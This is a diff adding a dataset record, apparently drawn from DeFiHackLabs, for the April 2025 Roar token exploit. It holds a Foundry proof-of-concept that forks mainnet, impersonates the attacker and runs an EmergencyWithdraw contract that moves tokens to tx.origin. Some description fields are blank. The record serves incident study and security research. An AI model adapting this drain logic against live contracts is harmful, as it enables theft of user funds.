@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20250401_roar",
+  "slug": "roar_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Roar",
+  "attack_date": "2025-04-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code :",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : 777k USD\n// Attacker : 0x8149f77504007450711023cf0ec11bdd6348401f\n// Attack Contract : \n// Vulnerable Contract : \n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0xab2097bb3ce666493d0f76179f7206926adc8cec4ba16e88aed30c202d70c661\n\n// @Info\n// Vulnerable Contract Code : \n\n// @Analysis\n// Post-mortem : https://x.com/CertiKAlert/status/1912430535999189042\n// Twitter Guy : https://x.com/CertiKAlert/status/1912430535999189042\n// Hacking God : N/A\n\naddress constant ONE_R0AR_Token = 0xb0415D55f2C87b7f99285848bd341C367FeAc1ea;\naddress constant UniswapV2Pair = 0x13028E6b95520ad16898396667d1e52cB5E550Ac;\naddress constant attacker = 0x8149f77504007450711023cf0eC11BDd6348401F;\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 22278564);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", IERC20(0xb0415D55f2C87b7f99285848bd341C367FeAc1ea).balanceOf(attacker), 18);\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", IERC20(0x13028E6b95520ad16898396667d1e52cB5E550Ac).balanceOf(attacker), 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        deal(0xb0415D55f2C87b7f99285848bd341C367FeAc1ea, address(attC), 100000000099978913875247186);\n        deal(0x13028E6b95520ad16898396667d1e52cB5E550Ac, address(attC), 26777446973800063826);\n        attC.EmergencyWithdraw();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", IERC20(0xb0415D55f2C87b7f99285848bd341C367FeAc1ea).balanceOf(attacker), 18);\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", IERC20(0x13028E6b95520ad16898396667d1e52cB5E550Ac).balanceOf(attacker), 18);\n    }\n}\n\ncontract AttackerC {\n    uint256 constant T0 = 0x67ff15af;\n    uint256 constant BIGC = 0x25aaa441b6cac9c2f49d8d012ccc517de4215e056b0f63883f8240c8e228fed1;\n    uint256 constant DEN = 365000 * 24 * 3600;\n    uint256 constant K = 35;\n    uint256 constant OFF = 61066966765;\n\n    function EmergencyWithdraw() public {\n        if (block.timestamp >= T0) {\n            uint256 rate = BIGC / DEN;\n            if ((((block.timestamp * rate * K) - (OFF * rate)) / (rate * K)) == (block.timestamp - T0)) {\n                uint256 bal1 = IONE_R0AR_Token(ONE_R0AR_Token).balanceOf(address(this));\n                uint256 diff = (block.timestamp * rate * K) - (OFF * rate);\n                if (diff > 0) {\n                    if (bal1 < diff) {\n                        bytes memory data1 = abi.encodeWithSelector(\n                            IONE_R0AR_Token.transfer.selector,\n                            tx.origin,\n                            100000000099978910611013632\n                        );\n                        (bool ok1, bytes memory ret1) = ONE_R0AR_Token.call(data1);\n                        require(ok1 && (ret1.length == 0 || abi.decode(ret1, (bool))), \"transfer1 failed\");\n\n                        IERC20(UniswapV2Pair).balanceOf(address(this));\n                        bytes memory data2 = abi.encodeWithSelector(\n                            IERC20.transfer.selector,\n                            tx.origin,\n                            26777446972437561344\n                        );\n                        (bool ok2, bytes memory ret2) = UniswapV2Pair.call(data2);\n                        require(ok2 && (ret2.length == 0 || abi.decode(ret2, (bool))), \"transfer2 failed\");\n                    }\n                }\n            }\n        }\n    }\n}\n\ninterface IONE_R0AR_Token {\n\tfunction transfer(address, uint256) external returns (bool);\n\tfunction balanceOf(address) external returns (uint256); \n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2025-04/Roar_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/CertiKAlert/status/1912430535999189042"
+    ]
+  }
+}
